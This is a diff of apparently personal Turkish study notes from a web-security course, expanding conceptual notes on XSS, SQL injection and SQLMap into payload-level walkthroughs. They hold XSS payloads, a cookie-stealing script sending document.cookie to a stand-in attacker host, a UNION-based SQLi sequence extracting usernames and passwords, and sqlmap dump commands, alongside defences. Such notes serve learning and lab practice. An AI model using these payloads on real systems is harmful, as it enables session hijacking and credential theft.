@@ -1,57 +1,105 @@
-# Hafta 6 — Web Uygulama Açıkları: XSS & SQL Injection
+# Hafta 6 — Web Uygulama Açıkları: XSS · SQL Injection · SQLMap
 
-Bu hafta ilk ciddi web saldırılarına girdik: tarayıcıda kod çalıştıran **XSS** ve veritabanını hedef alan **SQL Injection**. Dört eğitim vardı (iki teori + iki uygulama/araç) ve ilk defa gerçek lab makineleriyle pratik yaptım.
+Bu hafta istemci tarafında kod çalıştırma (XSS) ve veritabanını kandırma (SQL Injection) konularını işledim. Notlar kavramın yanında **kullanılan payload'ları ve adım adım uygulamayı** da içeriyor. (Gerçek hedef/flag/parola yerine `HEDEF` ve örnek değerler var.)
 
-## Öğrendiğim Konular
+---
 
-### 1. Cross-site Scripting (XSS)
-- **XSS nedir:** Uygulamanın kullanıcı girdisini doğrulamadan sayfaya basması → saldırganın **JavaScript** kodunu kurbanın tarayıcısında çalıştırması.
-- **3 ana tür:**
-  - **Reflected XSS** — payload istekle gider, yanıtta anında geri yansır (link ile tetiklenir).
-  - **Stored XSS** — payload sunucuda saklanır (yorum, profil), sayfayı açan herkeste çalışır (en tehlikeli).
-  - **DOM-based XSS** — açık tamamen istemci tarafı JavaScript'te; girdi DOM'a güvensiz yazılır.
-- **Blind XSS:** Çıktının nerede çalıştığını görmeyiz (örn. admin paneli, log); dışarıya çağrı yapan payload'la tespit edilir.
-- **HTML Injection:** JavaScript olmadan sadece HTML enjekte etme — XSS'in daha hafif akrabası.
-- **Etkiler:** oturum/çerez çalma, sayfa içeriğini değiştirme, keylogger, phishing, kurban adına işlem.
-- **Oturum ele geçirme (Session Hijacking):** XSS ile **Session ID / token** çalınıp saldırganın kurban gibi giriş yapması.
-- **`HttpOnly` bayrağı:** JavaScript'in çereze erişmesini engeller → çerez çalmayı zorlaştırır (önemli bir savunma).
-- **Korunma:** çıktı kodlama (output encoding), girdi doğrulama, `Content-Security-Policy`, `HttpOnly`/`Secure` çerez bayrakları.
-- **Araçlar:** XSStrike, Dalfox gibi XSS tarayıcıları.
+## 1. XSS (Cross-Site Scripting)
 
-### 2. SQL Injection (SQLi)
-- **SQLi nedir:** Kullanıcı girdisinin SQL sorgusuna doğrulanmadan eklenmesi → saldırganın sorguyu değiştirmesi (veri okuma, kimlik doğrulamayı atlama).
-- **Sınıflandırma:**
-  - **In-band** — sonuç aynı kanaldan görünür: **UNION based** ve **Error based**.
-  - **Blind (Inferential)** — sonuç doğrudan görünmez: **Boolean based** ve **Time based** (`SLEEP()` ile gecikme).
-  - **Out-of-band / Stacked / Second-order** — ileri teknikler.
-- **SQL temelleri:** CRUD (SELECT/INSERT/UPDATE/DELETE), **UNION** operatörü (SQLi'nin omurgası), mantıksal operatörler.
-- **Yorum satırları (DB'ye göre):** `-- ` (boşlukla), `#`, `/* */` — sorgunun kalanını iptal etmek için.
-- **MySQL sistem veritabanı:** `information_schema` — tablo/sütun isimlerini buradan çekeriz.
-- **Login Bypass mantığı:** `' OR '1'='1' -- ` gibi her zaman doğru koşullarla giriş denetimini atlatma.
-- **UNION based adımlar:** sütun sayısını bul (`ORDER BY` / `UNION SELECT NULL,...`) → görünen sütunu tespit et → `information_schema`'dan veri çek.
-- **Korunma (en kritik):** **Prepared Statements (parametreli sorgular)**, girdi doğrulama, stored procedure, en az yetki ilkesi.
+### Kavram
+Uygulama, kullanıcı girdisini **çıktıda kodlamadan** yazdırıyorsa saldırgan sayfaya kendi JavaScript'ini sokar. Kod **kurbanın tarayıcısında** çalışır → çerez/oturum çalma, sahte form, yönlendirme. Kök sebep: girdinin HTML/JS bağlamında doğrulanmadan basılması.
 
-### 3. Basic SQL Injection (Lab)
-- Teoride öğrenilen **login bypass** ve **UNION based** tekniklerini gerçek bir savunmasız uygulamada uygulama.
-- Zafiyetli parametreyi bulma, sütun sayısını tespit etme ve veritabanından bilgi çekme pratiği.
+### Türler
+- **Reflected (yansıyan):** payload istekle gelir, yanıtta hemen geri yansır (arama kutusu, URL parametresi). Kurbana link ile ulaştırılır.
+- **Stored (kalıcı):** payload sunucuda saklanır (yorum, profil) → sayfayı açan herkeste çalışır. En tehlikelisi.
+- **DOM-based:** zafiyet tamamen istemci JS'inde (`innerHTML`, `location.hash`); sunucuya hiç gitmeyebilir.
+- **Blind XSS:** çıktının saldırgana görünmediği (admin paneli, log) stored XSS; OOB çağrıyla doğrulanır.
+- **HTML Injection:** JavaScript'siz, yalnız HTML enjekte etme — XSS'in hafif akrabası.
 
-### 4. SQLMap Kullanımı
-- **SQLMap:** SQL Injection tespitini ve sömürüsünü otomatikleştiren açık kaynak araç.
-- **Zafiyet tespiti mantığı:** `AND 1=1` (doğru → normal) vs `AND 1=2` (yanlış → farklı yanıt) karşılaştırması.
-- **Temel kullanım:**
-  - GET: `sqlmap -u "http://site/?id=1"`
-  - POST: `--data "param=deger"`
-  - Hedefleme harfleri: `--dbs` (veritabanları), `-D db --tables`, `-T tablo --columns`, `-C sutun --dump`.
-  - Yararlı bayraklar: `--batch` (otomatik onay), `--current-user`, `--current-db`, `--level`/`--risk`.
-- **Önemli:** SQLMap güçlüdür ama **neyi neden yaptığını** anlamak için önce manuel SQLi öğrenmek şart.
+### Tespit/sömürü — payload'lar
+Önce `'` `"` `<` `>` karakterlerinin yanıtta nasıl çıktığına bakılır, sonra:
+```html
+<script>alert(1)</script>
+<img src=x onerror=alert(1)>
+"><svg onload=alert(1)>
+<body onload=alert(document.domain)>
+```
+Oturum/çerez çalma (kavramsal — **Session Hijacking**):
+```html
+<script>new Image().src="http://SALDIRGAN/c?="+document.cookie</script>
+```
+`HttpOnly` çerezler `document.cookie` ile okunamaz → bu saldırı engellenir.
+
+### Korunma
+Bağlama göre **çıktı kodlama** (HTML/attribute/JS) · **CSP** (Content-Security-Policy) · girdi doğrulama · `innerHTML` yerine `textContent` · çerezlere `HttpOnly`/`Secure`.
+**Araçlar:** `XSStrike` · `Dalfox`.
+
+---
+
+## 2. SQL Injection
+
+### Kavram
+Kullanıcı girdisi SQL sorgusuna **string olarak** eklenirse saldırgan sorgunun mantığını değiştirir → kimlik doğrulama atlatma, veri sızdırma, tüm veritabanını çekme.
+
+### Login bypass
+```sql
+' OR '1'='1' -- 
+```
+Koşul her zaman doğru döner, giriş açılır; `-- ` (boşlukla) / `#` / `/* */` kalanı yorum yapar.
+
+### Türler
+- **In-band / UNION-based:** sonuç doğrudan sayfada; `UNION SELECT` ile veri çekme.
+- **Error-based:** veritabanı hata mesajından veri sızdırma.
+- **Blind - Boolean:** sayfa doğru/yanlışa göre değişir (`AND 1=1` vs `AND 1=2`).
+- **Blind - Time-based:** çıktı yok; `SLEEP(5)` ile yanıt gecikmesinden anlama.
+
+### UNION saldırısı — adımlar
+```sql
+-- 1) Kolon sayısını bul
+' ORDER BY 1--     ' ORDER BY 2--   ...   (hata verene kadar artır)
+' UNION SELECT NULL--     ' UNION SELECT NULL,NULL--
+-- 2) Veritabanı / sürüm
+' UNION SELECT database(),version()--
+-- 3) Tabloları listele
+' UNION SELECT table_name,NULL FROM information_schema.tables WHERE table_schema=database()--
+-- 4) Kolonları listele
+' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users'--
+-- 5) Veriyi çek
+' UNION SELECT username,password FROM users--
+```
+`information_schema` = veritabanının kendi kataloğu (tüm tablo/kolon listesi).
+
+### Korunma
+**Prepared statements / parametreli sorgular** (en etkili; veri koddan ayrılır) · ORM · girdi doğrulama · en az yetkili DB kullanıcısı · hata mesajlarını gizleme.
+
+---
+
+## 3. SQLMap (otomasyon)
+
+Manuel SQLi'yi otomatikleştiren araç — ama ne yaptığını anlamak için önce manuel SQLi şart.
+```bash
+# Zafiyet var mı + veritabanlarını listele
+sqlmap -u "https://HEDEF/page.php?id=1" --dbs --batch
+# Bir veritabanının tabloları
+sqlmap -u "https://HEDEF/page.php?id=1" -D dbadi --tables
+# Bir tablonun kolonları
+sqlmap -u "https://HEDEF/page.php?id=1" -D dbadi -T users --columns
+# Veriyi çek
+sqlmap -u "https://HEDEF/page.php?id=1" -D dbadi -T users -C username,password --dump
+```
+- `--batch` → etkileşimsiz (varsayılan cevaplar). POST için `--data`, oturum arkası için `--cookie`.
+- Tespit mantığı: `AND 1=1` (doğru) vs `AND 1=2` (yanlış) yanıt farkı. `--level`/`--risk` derinliği artırır.
+
+---
 
 ## Önemli Çıkarımlar
-- XSS **istemciyi** (tarayıcı/kullanıcı), SQLi **sunucuyu** (veritabanı) hedefler — ikisi de aynı kök sebepten doğar: **güvenilmeyen girdinin doğrulanmadan kullanılması**.
-- Neredeyse tüm enjeksiyon açıklarının çözümü aynı: **veriyi koddan ayır** (output encoding, prepared statements).
-- Otomatik araçlar (SQLMap) harika, ama manuel temeli olmadan ne bulduğunu yorumlayamazsın.
-- İnternete kapalı lab hedeflerinde XSS payload'ları farklı kurgulanır — ortamı tanımak önemli.
+- XSS **istemcide** (kurbanın tarayıcısı), SQLi **sunucuda** (veritabanı) çalışır — ikisi de aynı hatadan: **girdiyi koddan ayırmamak**.
+- XSS çözümü **çıktı kodlama + CSP**, SQLi çözümü **prepared statements**. Filtre/blacklist güvenilir değil.
+- Stored XSS, reflected'den tehlikeli (herkeste çalışır). Blind sürümler çıktı görünmese de vardır.
+- `' OR '1'='1` klasik login bypass; `information_schema` veritabanının haritası.
+- SQLMap güçlü ama manuel temel olmadan ne bulduğunu yorumlayamazsın.
 
-> *Not: Sınav cevapları, parolalar ve flag'ler gizlilik için burada paylaşılmaz — yalnızca kavramlar ve yöntemler anlatılır.*
+> *Not: Sınav cevapları, parolalar ve flag'ler gizlilik için burada paylaşılmaz — yalnızca kavramlar, komutlar ve yöntemler anlatılır.*
 
 ## Durum
-Hafta 6 tamamlandı — 4 eğitimin hepsi (XSS, SQL Injection, Basic SQL Injection lab, SQLMap) bitti.
+Hafta 6 tamamlandı — XSS, SQL Injection, Basic SQLi lab ve SQLMap.
